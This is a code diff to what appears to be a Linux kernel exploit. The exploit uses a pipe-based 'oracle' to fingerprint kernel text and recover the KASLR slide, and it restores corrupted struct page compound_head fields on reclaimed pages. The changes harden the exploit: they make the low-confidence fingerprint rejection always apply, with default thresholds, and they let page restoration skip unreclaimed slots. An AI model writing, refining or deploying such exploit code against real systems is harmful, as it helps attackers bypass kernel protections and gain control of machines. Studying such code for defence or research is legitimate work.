@@ -3,6 +3,16 @@
 #if defined(PHYS_P0_ORACLE) && PHYS_P0_ORACLE
 #include P0_FINGERPRINT_HEADER
 
+/* A target that forgets these macros must not silently accept a low-confidence
+ * fingerprint: fall back to the calibrated defaults instead of skipping the
+ * check (the check is no longer inside an #ifdef). */
+#ifndef P0_FINGERPRINT_MIN_BEST
+#define P0_FINGERPRINT_MIN_BEST 5
+#endif
+#ifndef P0_FINGERPRINT_MIN_MARGIN
+#define P0_FINGERPRINT_MIN_MARGIN 3
+#endif
+
 int p0_gate_holders[PIPE_RECLAIM][2];
 int p0_gate_holders_initialized;
 
@@ -281,7 +291,6 @@ uintptr_t scan_p0_pipe_oracle(void) {
 /* Real kernel-text captures score 7-8/8 words with a wide lead; a
  * misdirected probe page (e.g. our own marker bytes) scores <=2 and must
  * be rejected so the attempt retries instead of committing a bad slide. */
-#ifdef P0_FINGERPRINT_MIN_BEST
   if (best_score < P0_FINGERPRINT_MIN_BEST ||
       best_score - second_score < P0_FINGERPRINT_MIN_MARGIN) {
     pr_warning("p0 fingerprint rejected low-confidence best=%d second=%d "
@@ -290,7 +299,6 @@ uintptr_t scan_p0_pipe_oracle(void) {
                P0_FINGERPRINT_MIN_BEST, P0_FINGERPRINT_MIN_MARGIN);
     return (uintptr_t)-1;
   }
-#endif
   return best_slide;
 }
 
@@ -328,12 +336,6 @@ uint64_t scan_p0_virtual_base_pointer(void) {
 #endif
 
 int restore_p0_oracle_pages(int fd) {
-  if (!p0_gate_page_struct && !p0_probe_page_struct) {
-    return 1;
-  }
-  if (!p0_gate_page_struct || !p0_probe_page_struct) {
-    return 0;
-  }
   uintptr_t pages[] = {
     p0_gate_page_struct,
     p0_probe_page_struct,
@@ -342,6 +344,11 @@ int restore_p0_oracle_pages(int fd) {
   int restored = 1;
 
   for (size_t index = 0; index < sizeof(pages) / sizeof(pages[0]); index++) {
+    if (pages[index] == 0) {
+      /* This slot was never reclaimed; skip it instead of refusing to restore
+       * the slot that was. */
+      continue;
+    }
     uintptr_t compound_head = pages[index] + STRUCT_PAGE_COMPOUND_HEAD_OFF;
     uint64_t before = 0;
     uint64_t after = UINT64_MAX;
